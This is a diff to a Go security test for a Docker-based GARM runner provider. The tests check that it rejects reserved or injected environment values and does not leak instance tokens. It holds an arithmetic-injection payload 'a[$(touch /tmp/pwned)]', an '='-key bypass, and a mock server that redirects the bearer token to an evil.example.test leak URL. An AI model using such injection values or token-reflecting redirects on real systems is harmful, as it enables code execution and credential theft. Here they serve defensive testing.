@@ -30,14 +30,17 @@ import (
 	"net/http/httptest"
 	"path/filepath"
 	"strings"
+	"sync/atomic"
 	"testing"
 
 	"github.com/TzuH-Hsu/garm-provider-docker/internal/spec"
 )
 
 // hardeningConfig writes a cache-disabled config whose operator allowlist lets
-// exactly MY_BENIGN_VAR and DISABLE_RUNNER_UPDATE through extra_env. Everything else
-// in extra_env fails closed by default.
+// exactly MY_BENIGN_VAR and DISABLE_RUNNER_UPDATE through extra_env. It also lists two
+// reserved names, which must be rejected all the same: without them the allowlist
+// would reject those names and hide a broken reserved-name check. Everything else in
+// extra_env fails closed by default.
 func hardeningConfig(t *testing.T, imageTag string) string {
 	t.Helper()
 	f := filepath.Join(t.TempDir(), "config.toml")
@@ -49,7 +52,7 @@ allow_unpinned_runner_image = true
 enabled = false
 
 [extra_specs]
-allowed_env = ["MY_BENIGN_VAR", "DISABLE_RUNNER_UPDATE"]
+allowed_env = ["MY_BENIGN_VAR", "DISABLE_RUNNER_UPDATE", "RUN_AS_ROOT", "GARM_CRED_WAIT_SECONDS"]
 `, imageTag))
 	return f
 }
@@ -77,19 +80,22 @@ func TestVerifyHardening(t *testing.T) {
 	reject := []struct {
 		name       string
 		extraSpecs string
+		reason     string
 	}{
-		{"RUN_AS_ROOT (hard-reserved, privilege escalation)", `{"extra_env": {"RUN_AS_ROOT": "true"}}`},
-		{"GARM_CRED_WAIT_SECONDS (hard-reserved, arith-injection RCE)", `{"extra_env": {"GARM_CRED_WAIT_SECONDS": "a[$(touch /tmp/pwned)]"}}`},
-		{"non-allowlisted benign var (fail-closed default)", `{"extra_env": {"NOT_ALLOWLISTED": "x"}}`},
-		{"env key containing '=' (charset bypass)", `{"extra_env": {"JIT_CONFIG_ENABLED=false": "x"}}`},
-		{"zero memory override 0GiB", `{"runner_memory": "0GiB"}`},
+		{"RUN_AS_ROOT (hard-reserved, privilege escalation)", `{"extra_env": {"RUN_AS_ROOT": "true"}}`, "may not set the hard-reserved variable"},
+		{"GARM_CRED_WAIT_SECONDS (hard-reserved, arith-injection RCE)", `{"extra_env": {"GARM_CRED_WAIT_SECONDS": "a[$(touch /tmp/pwned)]"}}`, "may not set the hard-reserved variable"},
+		{"non-allowlisted benign var (fail-closed default)", `{"extra_env": {"NOT_ALLOWLISTED": "x"}}`, "is not on the operator's allowlist"},
+		{"env key containing '=' (charset bypass)", `{"extra_env": {"JIT_CONFIG_ENABLED=false": "x"}}`, "extra_specs failed schema validation"},
+		{"zero memory override 0GiB", `{"runner_memory": "0GiB"}`, `extra_specs.runner_memory "0GiB"`},
 	}
 	for _, tc := range reject {
 		b := bootstrapFor("harden-reject", srv.URL, caBundle)
 		b.ExtraSpecs = json.RawMessage(tc.extraSpecs)
-		out, code := runProvider(t, bin, cfg, controllerID, "CreateInstance", "", &b)
+		out, stderr, code := runProviderIO(t, bin, cfg, controllerID, "CreateInstance", "", &b)
 		if code == 0 {
 			t.Errorf("[reject] %s unexpectedly SUCCEEDED (must fail closed): %s", tc.name, out)
+		} else if !strings.Contains(stderr, tc.reason) {
+			t.Errorf("[reject] %s was rejected for another reason, want %q in:\n%s", tc.name, tc.reason, stderr)
 		} else {
 			t.Logf("[reject] %s failed closed (exit=%d)", tc.name, code)
 		}
@@ -128,9 +134,11 @@ func TestVerifyHardening(t *testing.T) {
 		t.Logf("[accept] provider-injected DISABLE_RUNNER_UPDATE=true won the collision (pool's =false dropped)")
 	}
 	// Credential-invisibility still holds.
-	if strings.Contains(env, instanceToken) || strings.Contains(env, srv.URL) {
-		t.Errorf("[accept] runner env leaks the instance token or metadata URL")
+	if strings.Contains(env, srv.URL) {
+		t.Errorf("[accept] runner env leaks the metadata URL")
 	}
+	assertNoCredentialsInInspect(t, runnerName)
+	assertCredentialsDelivered(t, runnerName)
 
 	if _, delCode := runProvider(t, bin, cfg, controllerID, "DeleteInstance", "harden-accept", nil); delCode != 0 {
 		t.Errorf("[accept] DeleteInstance exit=%d, want 0", delCode)
@@ -141,9 +149,13 @@ func TestVerifyHardening(t *testing.T) {
 
 	// A hostile metadata redirect that reflects the bearer token into the redirect URL
 	// must not leak the token into the provider's logs.
+	var reflected atomic.Bool // the provider sent the token and got it back in a redirect
 	hostile := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		// Reflect the bearer token into a cleartext, non-loopback redirect target.
 		tok := strings.TrimPrefix(r.Header.Get("Authorization"), "Bearer ")
+		if tok == instanceToken {
+			reflected.Store(true)
+		}
 		http.Redirect(w, r, "http://evil.example.test/leak?token="+tok, http.StatusFound)
 	}))
 	defer hostile.Close()
@@ -152,6 +164,9 @@ func TestVerifyHardening(t *testing.T) {
 	hout, hstderr, hcode := runProviderIO(t, bin, cfg, controllerID, "CreateInstance", "", &hb)
 	if hcode == 0 {
 		t.Errorf("[redirect] CreateInstance against a hostile-redirect metadata server unexpectedly succeeded: %s", hout)
+	}
+	if !reflected.Load() {
+		t.Errorf("[redirect] the hostile server never got the instance token, so this proves nothing about a leak; stderr:\n%s", hstderr)
 	}
 	if strings.Contains(hstderr, instanceToken) {
 		t.Errorf("[redirect] TOKEN LEAK: the provider's logs (stderr) contain the instance token:\n%s", hstderr)
